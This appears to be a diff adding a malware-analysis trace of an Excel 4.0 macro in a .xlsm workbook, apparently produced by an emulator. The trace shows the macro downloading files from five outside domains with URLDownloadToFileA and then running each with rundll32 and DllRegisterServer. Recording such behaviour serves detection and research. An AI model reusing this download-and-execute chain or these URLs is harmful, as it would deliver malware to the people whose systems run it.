@@ -1,0 +1,43 @@
+DOC:document                                     , Load              , opened Excel macro-enabled workbook (.xlsm); container: OPC/OOXML ZIP package
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Doc1!AZ106
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Doc1!AZ106
+XLM:AZ109                                        , FullEvaluation    , SET.VALUE(BD108,"URLMo")
+XLM:AZ110                                        , FullEvaluation    , SET.VALUE(BD109,"URLDownloadToFile")
+XLM:AZ112                                        , FullEvaluation    , FORMULA.FILL("http://kristen.sbddev.com/ds/2803.gif",Doc1!BD112)
+XLM:AZ112                                        , FullEvaluation    , false
+XLM:AZ113                                        , FullEvaluation    , FORMULA.FILL("http://tienda.ventadigital.com.ar/ds/2803.gif",Doc1!BD113)
+XLM:AZ113                                        , FullEvaluation    , false
+XLM:AZ114                                        , FullEvaluation    , FORMULA.FILL("http://thirdstringcalifornia.com/ds/2803.gif",Doc1!BD114)
+XLM:AZ114                                        , FullEvaluation    , false
+XLM:AZ115                                        , FullEvaluation    , FORMULA.FILL("http://holmesservices.mobiledevsite.co/ds/2803.gif",Doc1!BD115)
+XLM:AZ115                                        , FullEvaluation    , false
+XLM:AZ116                                        , FullEvaluation    , FORMULA.FILL("http://nellaimasthanbiryani.com/ds/2803.gif",Doc1!BD116)
+XLM:AZ116                                        , FullEvaluation    , false
+XLM:AZ118                                        , FullEvaluation    , SET.VALUE(BD119,"JJCCBB")
+XLM:AZ120                                        , FullEvaluation    , SET.VALUE(Doc1!BD121,"rundll3")
+XLM:AZ121                                        , FullEvaluation    , Doc1!BD97()
+XLM:AZ121                                        , FullEvaluation    , true
+XLM:BD97                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://kristen.sbddev.com/ds/2803.gif","..\iekdhfe.dsk",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://kristen.sbddev.com/ds/2803.gif","..\iekdhfe.dsk",0,0) -> 0 [PartialEvaluation]
+XLM:BD98                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://tienda.ventadigital.com.ar/ds/2803.gif","..\iekdhfe.dsk1",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://tienda.ventadigital.com.ar/ds/2803.gif","..\iekdhfe.dsk1",0,0) -> 0 [PartialEvaluation]
+XLM:BD99                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://thirdstringcalifornia.com/ds/2803.gif","..\iekdhfe.dsk2",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://thirdstringcalifornia.com/ds/2803.gif","..\iekdhfe.dsk2",0,0) -> 0 [PartialEvaluation]
+XLM:BD100                                        , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://holmesservices.mobiledevsite.co/ds/2803.gif","..\iekdhfe.dsk3",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://holmesservices.mobiledevsite.co/ds/2803.gif","..\iekdhfe.dsk3",0,0) -> 0 [PartialEvaluation]
+XLM:BD101                                        , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://nellaimasthanbiryani.com/ds/2803.gif","..\iekdhfe.dsk4",0,0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://nellaimasthanbiryani.com/ds/2803.gif","..\iekdhfe.dsk4",0,0) -> 0 [PartialEvaluation]
+XLM:BD104                                        , FullEvaluation    , Doc1!BF109()
+XLM:BD104                                        , FullEvaluation    , false
+XLM:BF109                                        , HostAction        , EXEC("rundll32 ..\iekdhfe.dsk,DllRegisterServer")
+XLM:BF109                                        , FullEvaluation    , false
+XLM:BF110                                        , HostAction        , EXEC("rundll32 ..\iekdhfe.dsk1,DllRegisterServer")
+XLM:BF110                                        , FullEvaluation    , false
+XLM:BF111                                        , HostAction        , EXEC("rundll32 ..\iekdhfe.dsk2,DllRegisterServer")
+XLM:BF111                                        , FullEvaluation    , false
+XLM:BF112                                        , HostAction        , EXEC("rundll32 ..\iekdhfe.dsk3,DllRegisterServer")
+XLM:BF112                                        , FullEvaluation    , false
+XLM:BF113                                        , HostAction        , EXEC("rundll32 ..\iekdhfe.dsk4,DllRegisterServer")
+XLM:BF113                                        , FullEvaluation    , Doc1!BJ114()
+XLM:BF113                                        , FullEvaluation    , false
+XLM:BJ114                                        , End               , HALT()
